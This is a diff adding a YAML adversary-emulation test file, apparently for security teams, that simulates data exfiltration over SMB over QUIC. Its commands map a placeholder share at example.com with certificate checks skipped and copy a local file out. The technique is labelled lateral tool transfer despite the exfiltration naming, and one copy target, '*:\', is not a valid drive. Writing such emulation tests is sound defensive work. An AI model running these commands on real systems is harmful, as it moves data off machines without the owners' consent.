@@ -1,0 +1,43 @@
+technique_id: T1570
+name: Lateral Tool Transfer
+platform: windows
+tests:
+- name: Exfiltration Over SMB over QUIC (New-SmbMapping)
+  description: "Simulates an attacker exfiltrating data over SMB over QUIC using the\
+    \ New-SmbMapping command.\nPrerequisites:\n  - A file server running Windows Server\
+    \ 2022 Datacenter: Azure Edition\n  - A Windows 11 computer\n  - Windows Admin\
+    \ Center"
+  command: 'New-SmbMapping -RemotePath ''#{remote_path}'' -TransportType QUIC -SkipCertificateCheck
+
+    copy ''#{local_file}'' ''Z:\''
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_path:
+      description: The UNC path to the share on the file server
+      type: string
+      default: \\example.com\sales
+    local_file:
+      description: The local file to be transferred
+      type: path
+      default: C:\path\to\file.txt
+- name: Exfiltration Over SMB over QUIC (NET USE)
+  description: "Simulates an attacker exfiltrating data over SMB over QUIC using the\
+    \ NET USE command.\nPrerequisites:\n  - A file server running Windows Server 2022\
+    \ Datacenter: Azure Edition\n  - A Windows 11 computer\n  - Windows Admin Center"
+  command: 'NET USE * ''#{remote_path}'' /TRANSPORT:QUIC /SKIPCERTCHECK
+
+    copy ''#{local_file}'' ''*:\''
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_path:
+      description: The UNC path to the share on the file server
+      type: string
+      default: \\example.com\sales
+    local_file:
+      description: The local file to be transferred
+      type: path
+      default: C:\path\to\file.txt
